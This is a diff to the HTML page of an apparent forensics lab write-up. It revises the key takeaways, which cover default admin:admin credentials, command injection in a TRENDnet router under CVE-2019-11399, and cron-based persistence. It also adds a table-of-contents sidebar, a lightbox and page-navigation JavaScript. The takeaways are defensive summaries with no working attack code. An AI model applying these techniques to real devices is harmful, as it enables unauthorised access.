 <h2 class="text-2xl font-bold text-slate-100 mb-4 font-sans">Key Takeaways &amp; Security Insights</h2>
 <ul class="space-y-4 text-sm text-slate-300 font-sans my-4">
-<li class="flex items-start gap-2"><span class="text-cyan-400 mt-1">•</span><div><strong class="text-cyan-400 font-semibold font-mono">Default Credentials Risk:</strong> Administrative interfaces left with default credentials (<code class="font-mono text-cyan-400">admin:admin</code>) allow attackers immediate authentication and configuration access.</div></li>
-<li class="flex items-start gap-2"><span class="text-cyan-400 mt-1">•</span><div><strong class="text-cyan-400 font-semibold font-mono">Firmware Vulnerability Management:</strong> Unpatched embedded devices (<code class="font-mono text-cyan-400">CVE-2019-11399</code>) are highly susceptible to remote command injection via poorly sanitized form parameters.</div></li>
-<li class="flex items-start gap-2"><span class="text-cyan-400 mt-1">•</span><div><strong class="text-cyan-400 font-semibold font-mono">PCAP Form Analysis:</strong> In Wireshark, adding form data as custom columns significantly accelerates the triage of HTTP POST parameter abuse.</div></li>
+<li class="flex items-start gap-2"><span class="text-cyan-400 mt-1">•</span><div><strong class="text-cyan-400 font-semibold font-mono">Wireshark Form Data Column Customization:</strong> Right-clicking HTTP payload fields and adding them as custom columns drastically accelerates analysis of suspicious parameter manipulation.</div></li>
+<li class="flex items-start gap-2"><span class="text-cyan-400 mt-1">•</span><div><strong class="text-cyan-400 font-semibold font-mono">IoT Firmware Vulnerabilities:</strong> Outdated SOHO routers like the TRENDnet TEW-652BRU frequently suffer from command injection flaws (such as CVE-2019-11399) due to unvalidated configuration inputs.</div></li>
+<li class="flex items-start gap-2"><span class="text-cyan-400 mt-1">•</span><div><strong class="text-cyan-400 font-semibold font-mono">Persistence via Cron:</strong> Attackers targeting embedded Linux environments routinely leverage standard startup mechanisms such as <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">/etc/crontab</code> to ensure automatic execution upon device reboot.</div></li>
 </ul>
-</div>
-        </article>
-    </main>
+
+            </article>
+        </main>
+
+        <!-- RIGHT STICKY SIDEBAR: Progress Bar & Section Jump Links -->
+        <aside class="hidden lg:block sticky top-8">
+            <div class="bg-[#0B1120] border border-slate-800/80 rounded-2xl p-4 shadow-xl">
+                <div class="flex items-center justify-between mb-2">
+                    <span class="font-mono text-[10px] uppercase tracking-widest text-slate-400">Progress</span>
+                    <span id="read-progress-pct" class="font-mono text-[10px] text-emerald-400">0%</span>
+                </div>
+                <div class="w-full h-1.5 bg-slate-800 rounded-full overflow-hidden mb-4">
+                    <div id="read-progress-bar" class="h-full bg-emerald-400 transition-all duration-150" style="width: 0%"></div>
+                </div>
+                <p class="font-mono text-[10px] uppercase tracking-widest text-slate-500 mb-2">On This Page</p>
+                <ul id="toc-list" class="space-y-1 max-h-[65vh] overflow-y-auto pr-1 text-xs font-mono"></ul>
+            </div>
+        </aside>
+
+    </div>
+
+    <!-- Full-Res Screenshot Lightbox Modal -->
+    <div id="lightbox-modal" class="hidden fixed inset-0 z-50 bg-black/95 flex flex-col items-center justify-center p-4" onclick="closeLightbox()">
+        <p id="lightbox-caption" class="font-mono text-xs text-slate-300 mb-3"></p>
+        <img id="lightbox-img" src="" alt="" class="max-w-[95vw] max-h-[88vh] object-contain rounded border border-slate-700 shadow-2xl" onclick="event.stopPropagation()" />
+        <button type="button" class="mt-4 font-mono text-xs text-slate-400 hover:text-white border border-slate-700 px-4 py-1.5 rounded" onclick="closeLightbox()">Close (Esc)</button>
+    </div>
+
+    <script>
+        // Lightbox
+        function openLightbox(src, caption) {
+            document.getElementById('lightbox-img').src = src;
+            document.getElementById('lightbox-caption').textContent = caption;
+            document.getElementById('lightbox-modal').classList.remove('hidden');
+        }
+        function closeLightbox() {
+            document.getElementById('lightbox-modal').classList.add('hidden');
+            document.getElementById('lightbox-img').src = '';
+        }
+        document.addEventListener('keydown', (e) => { if (e.key === 'Escape') closeLightbox(); });
+
+        // Auto-build Scroll-Spy TOC (H2 sections + Q&A cards)
+        document.addEventListener('DOMContentLoaded', () => {
+            const article = document.querySelector('article');
+            const tocList = document.getElementById('toc-list');
+            const progressBar = document.getElementById('read-progress-bar');
+            const progressPct = document.getElementById('read-progress-pct');
+            if (!article || !tocList) return;
+
+            const targets = [];
+            let secIdx = 0;
+
+            article.querySelectorAll('h2, div.rounded-xl > p.font-medium').forEach((el) => {
+                const text = el.textContent.trim();
+                if (!text) return;
+                const isQuestion = el.tagName === 'P';
+                const id = el.id || `section-${secIdx++}`;
+                el.id = id;
+                el.classList.add('scroll-mt-8');
+
+                const li = document.createElement('li');
+                const a = document.createElement('a');
+                a.href = `#${id}`;
+                a.dataset.targetId = id;
+                a.className = isQuestion
+                    ? 'block py-1 pl-4 pr-2 rounded text-[11px] text-slate-500 hover:text-cyan-400 hover:bg-slate-800/40 truncate transition-colors border-l border-slate-800'
+                    : 'block py-1.5 px-2 rounded text-slate-300 hover:text-cyan-400 hover:bg-slate-800/40 truncate transition-colors font-semibold';
+                a.textContent = isQuestion ? text.slice(0, 32) + (text.length > 32 ? '…' : '') : text;
+                a.title = text;
+                li.appendChild(a);
+                tocList.appendChild(li);
+                targets.push({ el, link: a });
+            });
+
+            function updateProgress() {
+                const scrollTop = window.scrollY;
+                const docHeight = document.documentElement.scrollHeight - window.innerHeight;
+                const pct = docHeight > 0 ? Math.min(100, Math.max(0, Math.round((scrollTop / docHeight) * 100))) : 100;
+                progressBar.style.width = `${pct}%`;
+                progressPct.textContent = `${pct}%`;
+
+                let active = targets[0];
+                for (const item of targets) {
+                    if (item.el.getBoundingClientRect().top <= 140) active = item;
+                }
+                targets.forEach((item) => {
+                    item.link.classList.remove('text-emerald-400', 'bg-emerald-950/30', 'border-emerald-400');
+                });
+                if (active) {
+                    active.link.classList.add('text-emerald-400', 'bg-emerald-950/30', 'border-emerald-400');
+                }
+            }
+
+            window.addEventListener('scroll', updateProgress, { passive: true });
+            updateProgress();
+        });
+    </script>
 </body>
 </html>
